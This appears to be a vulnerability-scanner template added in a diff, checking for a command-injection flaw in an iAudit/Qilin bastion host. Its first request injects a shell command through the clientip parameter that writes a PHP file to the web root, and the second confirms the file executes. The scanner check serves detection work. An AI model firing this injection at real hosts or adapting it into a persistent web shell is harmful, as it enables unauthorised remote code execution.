@@ -1,0 +1,31 @@
+id: qilin-bastion-host-rce
+info:
+    name: iAudit-fortressaircraft-rce
+    author: xlens
+    severity: high
+    description: iAudit-fortressaircraft-rce
+    reference:
+        - https://yun.scdsjzx.cn/system/notice/detail/399d2dd0-94aa-4914-a8f6-e71f8dc8ac87
+    tags: xlens-seed,qilin-bastion-host-rce
+variables:
+    r2: '{{rand_base(10)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/get_luser_by_sshport.php?clientip=1;echo%20"<?php%20echo%20md5({{r2}});unlink(__FILE__);?>">/opt/freesvr/web/htdocs/freesvr/audit/{{r2}}.php;&clientport=1'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+    - id: r1
+      method: GET
+      path:
+        - '{{BaseURL}}/{{r2}}.php'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(md5(r2)))
+flow: http(0) && http(1)
